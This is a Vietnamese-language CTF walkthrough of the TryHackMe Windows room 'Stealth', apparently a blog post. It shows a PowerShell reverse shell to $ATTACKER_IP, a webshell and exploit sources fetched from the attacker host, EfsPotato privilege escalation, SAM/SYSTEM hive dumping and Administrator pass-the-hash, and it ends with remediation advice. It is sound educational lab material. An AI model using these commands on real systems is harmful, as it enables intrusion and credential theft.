@@ -1,0 +1,194 @@
+---
+title: 'Stealth'
+description: 'Một web app PowerShell Script Analyser chạy bất kỳ .ps1 nào được upload để lấy foothold; webshell thả vào webroot Apache chạy với SeImpersonatePrivilege, nên EfsPotato dump hive SAM/SYSTEM và pass-the-hash đưa ta lên Administrator.'
+date: 2026-08-01
+platform: tryhackme
+room: 'Stealth'
+roomUrl: 'https://tryhackme.com/room/stealth'
+difficulty: medium
+tags:
+  - 'web'
+  - 'file-upload'
+  - 'rce'
+  - 'windows'
+  - 'pass-the-hash'
+  - 'privesc'
+  - 'php'
+vulnClasses:
+  - 'unrestricted file upload'
+  - 'security patch bypass'
+translation: done
+draft: false
+---
+
+## **TryHackMe: Stealth — Foothold Từ Upload PowerShell, EfsPotato, Và Pass-the-Hash Lên Administrator**
+
+_Walkthrough cho phòng boot2root Windows "Stealth" trên TryHackMe. Một web app "PowerShell Script Analyser" trên 8080/8443 chạy bất kỳ_ _`.ps1`_ _nào bạn upload, nên một script reverse shell cho ta foothold với quyền_ _`evader`\*\*. Mã thực thi bên trong ngữ cảnh dịch vụ Apache mang theo_ _`SeImpersonatePrivilege`\*\*, nên ta thả một webshell, biên dịch_ **_EfsPotato_** _(một bản bypass bản vá CVE-2021-36942) ngay trên máy bằng trình biên dịch .NET, và dùng nó để chạy một lệnh backup registry SAM/SYSTEM với quyền SYSTEM. secretsdump lấy được hash NTLM của Administrator, và pass-the-hash qua WinRM kết thúc máy._
+
+> Flag và hash được che. IP máy tấn công hiển thị dưới dạng `$ATTACKER_IP` và octet log mục tiêu là `10.x.x.x`. Stealth là phòng luyện tập hợp pháp trên TryHackMe; mọi thao tác được thực hiện trên mục tiêu được phép đó.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Cổng 8080/8443 phục vụ một **PowerShell Script Analyser** (Apache + PHP, XAMPP) **thực thi bất kỳ** **`.ps1`** **nào bạn upload**. Ta upload một PowerShell reverse shell → foothold là **evader** (medium integrity). User flag ẩn sau một blob base64 (`encodedflag`) trỏ tới một `.php` ẩn trên cổng 8000 mà chỉ hiển sau khi ta xoá `log.txt` của nó → **user.txt**. `PrivescCheck` chỉ ra dịch vụ Apache2.4, và mã chạy bên trong ngữ cảnh dịch vụ Apache giữ **`SeImpersonatePrivilege`** — nên từ một **p0wny webshell** đã thả, ta biên dịch **EfsPotato** (`exploit.cs`, một **bản bypass CVE-2021-36942**) và một helper `backup.cs` bằng `csc.exe`, rồi chạy `exploit.exe backup.exe` để thực thi **`reg save HKLM\SAM`** **/** **`HKLM\SYSTEM`** **với quyền SYSTEM**. Ta kéo hive về qua cổng web, chạy **`impacket-secretsdump`** để lấy **hash NTLM của Administrator**, và **evil-winrm pass-the-hash** → **root.txt**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-tun0-ip>
+```
+
+```text
+PORT     STATE SERVICE        VERSION
+139/tcp  open  netbios-ssn    Microsoft Windows netbios-ssn
+445/tcp  open  microsoft-ds
+3389/tcp open  ms-wbt-server  Microsoft Terminal Services   # host: HostEvasion
+5985/tcp open  http           Microsoft HTTPAPI httpd 2.0    # WinRM
+8000/tcp open  http           PHP cli server
+8080/tcp open  http           Apache httpd 2.4.56 (Win64) PHP/8.0.28   # PowerShell Script Analyser
+8443/tcp open  ssl/http       Apache httpd 2.4.56 (Win64) PHP/8.0.28
+```
+
+"PowerShell Script Analyser" trên 8080/8443 là điểm xâm nhập; 8000 là một PHP server riêng phục vụ trang user flag; WinRM (5985) là lối ra của privesc.
+
+### **Bước 1 — Upload PowerShell reverse shell (foothold là evader)**
+
+App nhận một script PowerShell và chạy nó. Ta upload một `.ps1` kết nối ngược về:
+
+```text
+# revshell.ps1 (abbreviated) — connects to the listener and pipes a shell
+$TCPClient = New-Object Net.Sockets.TCPClient('$ATTACKER_IP', 4444)
+$NetworkStream = $TCPClient.GetStream()
+...
+```
+
+Upload nó, đợi vài giây cho analyser chạy, và bắt shell:
+
+```text
+nc -lvnp 4444
+# connect from 10.x.x.x
+SHELL> whoami
+# hostevasion\evader
+```
+
+<Callout type="insight">
+
+App làm đúng như tên gọi — nó **chạy script bạn đưa cho nó**. Không có sandbox phân tích: "upload một PowerShell script để phân tích" chính là thực thi mã không giới hạn với quyền của web server.
+
+</Callout>
+
+### **Bước 2 — Lấy user flag**
+
+Desktop của evader có một `encodedflag` — một blob base64 giả dạng certificate:
+
+```text
+SHELL> more C:\Users\evader\Desktop\encodedflag
+-----BEGIN CERTIFICATE-----
+<base64>
+-----END CERTIFICATE-----
+
+echo '<base64>' | base64 -d
+# You can get the flag by visiting the link http://<IP_OF_THIS_PC>:8000/asdasdadasdjakjdnsdfsdfs.php
+```
+
+Trang đó chỉ hiển flag khi ta xóa cái log cũ mà nó kiểm tra, nằm dưới webroot XAMPP:
+
+```text
+SHELL> cd C:\xampp\htdocs\uploads
+SHELL> del log.txt
+# refresh http://$IP:8000/asdasdadasdjakjdnsdfsdfs.php -> THM{<redacted>}
+```
+
+### **Bước 3 — Liệt kê: dịch vụ Apache + SeImpersonate**
+
+Shell tương tác chỉ có `SeChangeNotifyPrivilege` — không có gì khai thác được. Ta upload và chạy **PrivescCheck**:
+
+```text
+powershell -ep bypass -c ". .\PrivescCheck.ps1; Invoke-PrivescCheck"
+# Services - Image File Permissions:
+#   Name: Apache2.4   User: .\evader   ModifiablePath: C:\xampp\apache\bin\httpd.exe
+#   Status: Vulnerable - Severity: High
+```
+
+Web server chạy dưới dạng một service, và mã thực thi bên trong ngữ cảnh service Apache đó giữ `SeImpersonatePrivilege` — điều kiện tiên quyết cho một đòn "potato". Vì vậy ta thả một PHP webshell vào webroot và điều khiển privesc từ đó:
+
+```text
+curl http://$ATTACKER_IP/p0wny-shell.php -o p0wny-shell.php
+# browse to http://$IP:8080/p0wny-shell.php
+```
+
+### **Bước 4 — EfsPotato → backup SAM/SYSTEM với quyền SYSTEM**
+
+Máy có sẵn trình biên dịch .NET Framework, nên ta biên dịch exploit ngay trên mục tiêu. `exploit.cs` là **EfsPotato** (EfsRpcEncryptFileSrv, một bản bypass CVE-2021-36942); `backup.cs` chỉ gọi `reg save` cho hive SAM và SYSTEM:
+
+```text
+// backup.cs (core)
+ExecuteCommand("reg.exe", "save HKLM\\SYSTEM C:\\xampp\\htdocs\\system.bak");
+ExecuteCommand("reg.exe", "save HKLM\\SAM C:\\xampp\\htdocs\\sam.bak");
+```
+
+Biên dịch cả hai bằng `csc.exe` của framework, rồi để EfsPotato chạy helper backup với quyền SYSTEM:
+
+```text
+SHELL> curl http://$ATTACKER_IP/backup.cs  -o backup.cs
+SHELL> curl http://$ATTACKER_IP/exploit.cs -o exploit.cs
+SHELL> C:\Windows\Microsoft.NET\Framework\v4.0.30319\csc.exe exploit.cs -nowarn:1691,618
+SHELL> C:\Windows\Microsoft.NET\Framework\v4.0.30319\csc.exe backup.cs
+SHELL> exploit.exe backup.exe
+# [+] Current user: HOSTEVASION\evader
+# [+] Pipe: \pipe\lsarpc  ... process created
+# Backup completed successfully.
+```
+
+### **Bước 5 — secretsdump → pass-the-hash → root.txt**
+
+Hive rơi vào webroot, nên ta kéo chúng về qua cổng Apache và trích xuất các hash cục bộ:
+
+```text
+wget http://$IP:8080/sam.bak
+wget http://$IP:8080/system.bak
+impacket-secretsdump -sam sam.bak -system system.bak local
+# Administrator:500:...:<redacted>:::
+```
+
+Rồi chuyển thẳng hash Administrator sang WinRM — không cần crack:
+
+```text
+evil-winrm -i $IP -u Administrator -H <redacted>
+# *Evil-WinRM* PS C:\Users\Administrator\Desktop> cat flag.txt
+# THM{<redacted>}
+```
+
+### **Impact**
+
+<Callout type="critical">
+
+**Nghiêm trọng — từ không xác thực lên Administrator (CVSS 3.1 \~9.8,** **`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`\*\***).\*\* Một web app thực thi PowerShell được upload chính là thực thi mã từ xa không xác thực; mã trong ngữ cảnh service sinh ra giữ `SeImpersonatePrivilege`, và EfsPotato (một bypass mạo danh chưa được vá) biến nó thành thực thi ở mức SYSTEM. Dump hive SAM/SYSTEM cho ra hash NTLM của Administrator cục bộ, có thể tái dùng qua WinRM bằng pass-the-hash — không cần crack mật khẩu.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Không bao giờ thực thi script được upload.** Nếu app phải phân tích PowerShell, hãy phân tích tĩnh trong một sandbox khoá chặt, không mạng và không shell — và bắt xác thực mới cho upload.
+2. **Vá host** để EfsPotato / các bypass mạo danh loại CVE-2021-36942 không còn hoạt động, và gỡ `SeImpersonatePrivilege` khỏi các service account không cần.
+3. **Không chạy web server dưới dạng một service cục bộ đặc quyền**; dùng một service account ít đặc quyền, không có quyền mạo danh.
+4. **Bảo vệ hive SAM/SYSTEM** — hạn chế `reg save` và giám sát việc xuất hive vào các thư mục được web phục vụ.
+
+</Callout>
+
+### **Điểm rút ra**
+
+- **"Phân tích script này" thường nghĩa là "chạy script này."** Một upload mà thực thi chính là RCE, không bàn cãi.
+- **Ngữ cảnh service nắm giữ chìa khoá.** Một shell trông như không đặc quyền vẫn có thể giữ `SeImpersonatePrivilege` khi nó chạy bên trong một service — luôn kiểm tra mã của bạn đang chạy ở đâu, không chỉ `whoami /priv` trong shell đầu tiên.
+- **Potato vẫn còn trên thực đơn.** Trên host chưa vá, EfsPotato biến `SeImpersonatePrivilege` thành SYSTEM trong một bước.
+- **Dump, đừng crack.** SAM/SYSTEM → secretsdump → pass-the-hash tới Administrator mà không cần biết mật khẩu.
+
+Cảm ơn bạn đã đọc. Stealth là một chuỗi gọn gàng từ một upload "analyser" cẩu thả lên Administrator đầy đủ — nhắc ta rằng thực thi đầu vào người dùng, và để quyền mạo danh trên một service, mỗi cái đều là con đường thẳng tới SYSTEM.
